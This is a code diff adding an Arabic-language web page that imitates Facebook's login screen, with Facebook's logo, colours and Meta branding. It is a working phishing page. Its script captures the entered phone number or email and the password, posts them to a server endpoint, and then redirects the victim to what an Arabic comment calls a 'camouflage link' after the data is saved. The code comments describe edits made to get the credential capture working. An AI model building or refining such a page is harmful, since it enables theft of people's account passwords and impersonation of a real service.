@@ -1,0 +1,212 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول إلى فيسبوك</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #ffffff;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: space-between;
+            height: 100vh;
+            box-sizing: border-box;
+            color: #1c1e21;
+        }
+
+        .top-lang {
+            padding-top: 15px;
+            font-size: 14px;
+            color: #4b4f56;
+        }
+
+        .main-container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            width: 100%;
+            max-width: 320px;
+            padding: 0 16px;
+        }
+
+        .fb-logo-wrapper {
+            width: 72px;
+            height: 72px;
+            margin-bottom: 40px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .fb-logo {
+            width: 100%;
+            height: 100%;
+        }
+
+        .inputs-wrapper {
+            width: 100%;
+            margin-bottom: 12px;
+        }
+
+        .input-field {
+            width: 100%;
+            height: 50px;
+            margin-bottom: 12px;
+            padding: 0 14px;
+            font-size: 16px;
+            border: 1px solid #ccd0d5;
+            border-radius: 8px;
+            box-sizing: border-box;
+            background-color: #ffffff;
+            outline: none;
+            text-align: right;
+        }
+
+        .input-field::placeholder {
+            color: #90949c;
+        }
+
+        .login-btn {
+            width: 100%;
+            height: 48px;
+            background-color: #0064e0;
+            border: none;
+            border-radius: 24px;
+            color: #ffffff;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 4px;
+            margin-bottom: 20px;
+        }
+
+        .forgot-pass {
+            font-size: 14px;
+            color: #1c1e21;
+            text-decoration: none;
+            margin-bottom: 80px;
+        }
+
+        .footer {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            width: 100%;
+            padding-bottom: 20px;
+        }
+
+        .create-btn {
+            width: calc(100% - 32px);
+            max-width: 320px;
+            height: 48px;
+            background-color: transparent;
+            border: 1px solid #0064e0;
+            border-radius: 24px;
+            color: #0064e0;
+            font-size: 15px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-bottom: 20px;
+        }
+
+        .meta-logo-wrapper {
+            height: 16px;
+            margin-bottom: 12px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .meta-logo {
+            height: 100%;
+            width: auto;
+        }
+
+        .footer-links {
+            font-size: 12px;
+            color: #737373;
+        }
+
+        .footer-links span {
+            margin: 0 4px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="top-lang">العربية</div>
+
+    <div class="main-container">
+        <div class="fb-logo-wrapper">
+            <svg class="fb-logo" viewBox="0 0 36 36" width="50" height="50">
+                <path fill="#1877F2" d="M36 18c0-9.94-8.06-18-18-18S0 8.06 0 18c0 8.98 6.59 16.42 15.19 17.73v-12.5h-4.57V18h4.57v-3.95c0-4.51 2.68-7 6.81-7 1.97 0 4.03.36 4.03.36v4.42h-2.27c-2.23 0-2.93 1.39-2.93 2.82V18h5.02l-.8 5.23h-4.22v12.5C29.41 34.42 36 26.98 36 18z"/>
+            </svg>
+        </div>
+
+        <!-- 
+          التعديل الأول: أضفنا <form id="loginForm"> ليغلف الحقول والزر 
+        -->
+        <form id="loginForm">
+            <div class="inputs-wrapper">
+                <!-- التعديل الثاني: أضفنا id="username" و id="password" -->
+                <input type="text" id="username" class="input-field" placeholder="رقم الهاتف المحمول أو البريد الإلكتروني" required>
+                <input type="password" id="password" class="input-field" placeholder="كلمة السر" required>
+            </div>
+
+            <!-- التعديل الثالث: جعلنا نوع الزر type="submit" -->
+            <button type="submit" class="login-btn">تسجيل الدخول</button>
+        </form>
+
+        <a href="#" class="forgot-pass">هل نسيت كلمة السر؟</a>
+        
+        <!-- مكان مخصص لعرض رسالة الخطأ إن وجدت -->
+        <div id="msg" style="color: red; text-align: center; margin-top: 10px;"></div>
+    </div>
+
+    <div class="footer">
+        <button class="create-btn">إنشاء حساب جديد</button>
+        
+        <div class="meta-logo-wrapper">
+            <img src="https://cdn.phototourl.com/free/2026-07-23-7325a519-071f-4247-9668-964c1f0bd73b.png" alt="شعار ميتا" class="meta-logo" width="60">
+        </div>
+
+        <div class="footer-links">
+            حول<span>•</span>مساعدة<span>•</span>المزيد
+        </div>
+    </div>
+
+    <script>
+        // الجافا سكريبت كما هي بدون تغيير لأنها الآن مرتبطة بشكل صحيح بالتصميم
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault(); // منع إعادة تحميل الصفحة
+
+            // الآن الجافا سكريبت ستجد هذه الحقول لأننا أضفنا الـ ID لها في الـ HTML
+            const user = document.getElementById('username').value;
+            const pass = document.getElementById('password').value;
+
+            try {
+                // إرسال البيانات عبر POST Request للسيرفر
+                const response = await fetch('/api/login', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ username: user, password: pass })
+                });
+
+                const result = await response.json();
+
+                if (result.success) {
+                    // التوجيه الفوري لرابط التمويه بعد حفظ البيانات
+                    window.location.href = result.redirect_url;
+                }
+            } catch (error) {
+                document.getElementById('msg').textContent = 'حدث خطأ في الاتصال';
+            }
+        });
+    </script>
+</body>
+</html>
